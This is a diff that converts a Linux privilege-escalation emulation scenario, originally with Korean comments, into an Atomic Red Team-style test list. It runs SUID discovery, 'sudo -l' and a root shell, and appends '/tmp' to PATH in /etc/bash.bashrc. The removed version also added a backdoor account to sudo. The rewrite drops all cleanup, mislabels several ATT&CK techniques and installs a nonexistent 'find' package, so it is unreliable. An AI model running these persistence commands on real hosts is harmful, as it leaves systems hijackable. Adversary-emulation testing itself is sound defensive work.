@@ -1,79 +1,92 @@
-scenario: Linux Privilege Escalation via Sudo Misconfiguration
-description: 낮은 권한 사용자에서 sudo 설정 오류를 이용해 root 권한 획득
-objective: privilege_escalation
+scenario: Linux Privilege Escalation
+description: privilege escalation on Linux server
 platform: linux
-severity: high
-tactics:
-  - discovery
-  - privilege-escalation
-  - persistence
-
-variables:
-  VICTIM_USER: 낮은 권한 사용자 계정
-
-tests:
-
-  # 1단계: 정찰 — sudo 권한 확인
-  - id: recon-01
-    phase: discovery
-    technique: T1037
-    name: sudo 권한 열람
+atomic_tests:
+- name: id
+  auto_generated_guid: cb9cc32f-e490-4e60-94d8-eccc1fa837e3
+  description: '[discovery] T1033 — id'
+  attack_technique: T1033
+  supported_platforms:
+  - linux
+  input_arguments: {}
+  executor:
+    name: sh
     target: victim
-    command: sudo -n -l
-    expected_output: (ALL) NOPASSWD
-    timeout: 10
-    on_failure: stop
+    elevation_required: false
+    command: 'id
 
-  # 2단계: 권한 상승 — sudo로 root 획득
-  - id: privesc-01
-    phase: privilege-escalation
-    technique: T1548.003
-    name: sudo로 root shell 획득
+      '
+    cleanup_command: ''
+  expected_output: uid=[0-9]+
+- name: find / -perm -4000 -print
+  auto_generated_guid: 11d302a2-c0ad-43fb-a9b0-b8cfe214bbe1
+  description: '[discovery] T1044 — find / -perm -4000 -print'
+  attack_technique: T1044
+  supported_platforms:
+  - linux
+  input_arguments: {}
+  executor:
+    name: sh
     target: victim
-    command: sudo /bin/bash -c 'id'
-    expected_output: uid=0\(root\)
-    timeout: 15
-    depends_on: recon-01
-    on_failure: stop
+    elevation_required: false
+    command: 'find / -perm -4000 -print
 
-  # 3단계: 정찰 — SUID 바이너리 탐색 (추가 공격 경로 확인)
-  - id: recon-02
-    phase: discovery
-    technique: T1044
-    name: SUID 바이너리 탐색
+      '
+    cleanup_command: ''
+  expected_output: /usr/bin/sudo
+  depends_on: cb9cc32f-e490-4e60-94d8-eccc1fa837e3
+  dependencies:
+  - description: find must be installed
+    prereq_command: which find
+    get_prereq_command: apt-get install -y find 2>/dev/null || true
+- name: sudo -l
+  auto_generated_guid: 9d2feea2-f3a3-40d2-aa0c-4f7ef386c124
+  description: '[privilege-escalation] T1548.003 — sudo -l'
+  attack_technique: T1548.003
+  supported_platforms:
+  - linux
+  input_arguments: {}
+  executor:
+    name: sh
     target: victim
-    command: find / -perm -4000 -print 2>/dev/null
-    expected_output: /bin/
-    timeout: 30
-    depends_on: privesc-01
-    on_failure: continue
+    elevation_required: true
+    command: 'sudo -l
 
-  # 4단계: 지속성 — PATH 환경변수 조작
-  - id: persist-01
-    phase: persistence
-    technique: T1574.007
-    name: PATH 환경변수 조작
+      '
+    cleanup_command: ''
+  expected_output: (ALL) NOPASSWD
+  depends_on: 11d302a2-c0ad-43fb-a9b0-b8cfe214bbe1
+- name: sudo /bin/bash -c 'id'
+  auto_generated_guid: c6c3c864-b6f7-4790-a8e9-d5a91f9edcca
+  description: '[persistence] T1543 — sudo /bin/bash -c ''id'''
+  attack_technique: T1543
+  supported_platforms:
+  - linux
+  input_arguments: {}
+  executor:
+    name: sh
     target: victim
-    command: echo 'export PATH=/tmp:$PATH' >> /etc/bash.bashrc
-    expected_output: null
-    timeout: 10
-    depends_on: privesc-01
-    on_failure: continue
+    elevation_required: true
+    command: 'sudo /bin/bash -c ''id''
 
-  # 5단계: 지속성 — 백도어 계정 sudo 권한 부여
-  - id: persist-02
-    phase: persistence
-    technique: T1543
-    name: 백도어 계정 sudo 권한 부여
+      '
+    cleanup_command: ''
+  expected_output: uid=0\(root\)
+  depends_on: 9d2feea2-f3a3-40d2-aa0c-4f7ef386c124
+- name: echo 'export PATH=/tmp:$PATH' >> /etc/bash.bashrc
+  auto_generated_guid: 61b0b0b7-ee29-473b-bc0b-5678babc80f3
+  description: '[privilege-escalation] T1574.007 — echo ''export PATH=/tmp:$PATH''
+    >> /etc/bash.bashrc'
+  attack_technique: T1574.007
+  supported_platforms:
+  - linux
+  input_arguments: {}
+  executor:
+    name: sh
     target: victim
-    command: sudo usermod -aG sudo {{VICTIM_USER}}
-    expected_output: null
-    timeout: 10
-    depends_on: privesc-01
-    on_failure: continue
+    elevation_required: false
+    command: 'echo ''export PATH=/tmp:$PATH'' >> /etc/bash.bashrc
 
-cleanup:
-  - target: victim
-    command: sed -i '/PATH=\/tmp/d' /etc/bash.bashrc
-  - target: victim
-    command: sudo gpasswd -d {{VICTIM_USER}} sudo
+      '
+    cleanup_command: ''
+  depends_on: c6c3c864-b6f7-4790-a8e9-d5a91f9edcca
